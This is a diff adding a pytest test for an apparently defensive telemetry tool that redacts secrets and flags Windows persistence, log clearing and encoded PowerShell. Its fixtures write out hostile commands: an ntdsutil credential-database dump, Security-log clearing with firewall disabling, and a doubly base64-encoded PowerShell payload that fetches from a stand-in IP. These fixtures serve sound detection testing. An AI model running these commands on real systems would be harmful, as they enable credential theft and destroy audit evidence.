@@ -480,5 +480,74 @@ def test_privacy_prose_linux_home_lsass_autorun_and_scheduled_task_hardening():
     assert any("LSASS/SAM" in r for r in tasks["suspicious_tasks"][0]["reasons"])
 
 
+def test_defender_event_ids_wmi_persistence_nested_ps_and_env_collector_privacy(monkeypatch):
+    import base64
+    import sys
+    from sysadmin_telemetry.tools import env_diagnostic_collector as edc
+    from sysadmin_telemetry.tools._privacy import sanitize_command_string
+    from sysadmin_telemetry.tools.autorun_persistence_guard import execute_autorun_persistence_guard
+    from sysadmin_telemetry.tools.event_log_auditor import execute_event_log_auditor
+    from sysadmin_telemetry.tools.process_sentinel import execute_process_sentinel
+    from sysadmin_telemetry.tools.scheduled_task_inspector import execute_scheduled_task_inspector
 
+    scrubbed = sanitize_command_string("--secret-key sk_9911 sk-proj-short123456")
+    assert scrubbed == sanitize_command_string(scrubbed)
+    assert "sk_9911" not in scrubbed
+    assert "sk-proj-short123456" not in scrubbed
+
+    assert "/home/[REDACTED-USER]/app" in edc.redact_sensitive_value("CUSTOM_PATH", "/home/abdelrahman/app")
+    assert edc.redact_sensitive_value("CUSTOM_KEY", "gsk_abcd1234567890") == "********"
+    monkeypatch.setattr(sys, "executable", r"C:\Users\abdelrahman\venv\python.exe")
+    env_res = edc.execute_env_diagnostic_collector()
+    assert "abdelrahman" not in env_res["diagnostics"]["python"]["executable"]
+    assert "[REDACTED-USER]" in env_res["diagnostics"]["python"]["executable"]
+
+    ev_res = execute_event_log_auditor(
+        log_name="Security",
+        events_override=[
+            {"Event ID": "5001", "Level": "Warning", "Source": "Defender", "Date": "2026-12-07"},
+            {"Event ID": "5007", "Level": "Information", "Source": "Defender", "Date": "2026-12-07"},
+            {"Event ID": "1116", "Level": "Warning", "Source": "Defender", "Date": "2026-12-07"},
+            {"Event ID": "4728", "Level": "Information", "Source": "Security", "Date": "2026-12-07"},
+        ],
+    )
+    assert ev_res["anti_forensics_count"] == 4
+    notes = " ".join(e["security_note"] for e in ev_res["anti_forensics_events"])
+    for ev_code in ("Event 5001", "Event 5007", "Event 1116", "Event 4728"):
+        assert ev_code in notes
+
+    auto = execute_autorun_persistence_guard(
+        registry_override=[
+            {"hive": "HKCU_Run", "name": "Wmi", "command": "CommandLineEventConsumer FilterToConsumerBinding"},
+            {"hive": "HKLM_Run", "name": "Ntds", "command": "ntdsutil.exe 'ac i ntds' ifm"},
+        ],
+        startup_override=[],
+    )
+    assert auto["flagged_suspicious_count"] == 2
+    assert any("WMI event-subscription" in f["reason"] for f in auto["flagged_entries"])
+
+    tasks = execute_scheduled_task_inspector(
+        tasks_override=[
+            {"name": "\\Custom\\Clear", "action": "wevtutil.exe cl Security && netsh advfirewall set allprofiles state off", "status": "Ready", "next_run": "N/A"},
+            {"name": "\\Custom\\WMI", "action": "CommandLineEventConsumer", "status": "Ready", "next_run": "N/A"},
+        ]
+    )
+    assert tasks["suspicious_count"] == 2
+    assert any("audit defense tamper" in " ".join(t["reasons"]) for t in tasks["suspicious_tasks"])
+
+    inner = "wevtutil cl Security; Invoke-RestMethod http://198.51.100.88/st2"
+    inner_b64 = base64.b64encode(inner.encode("utf-16-le")).decode("ascii")
+    outer = f"powershell -nop -enc {inner_b64}"
+    outer_b64 = base64.b64encode(outer.encode("utf-16-le")).decode("ascii")
+    ps_res = execute_process_sentinel(
+        processes_override=[
+            {"image": "cmd.exe", "pid": 4444, "mem_mb": 12.0, "command_line": f"cmd /c powershell -e {outer_b64}"}
+        ]
+    )
+    assert ps_res["anomalous_count"] == 1
+    proc = ps_res["anomalous_processes"][0]
+    assert " | " in proc["decoded_payload"]
+    assert "wevtutil cl Security" in proc["decoded_payload"]
+    assert "198.51.100.88" not in proc["decoded_payload"]
+    assert "[REDACTED-IP]" in proc["decoded_payload"]
 
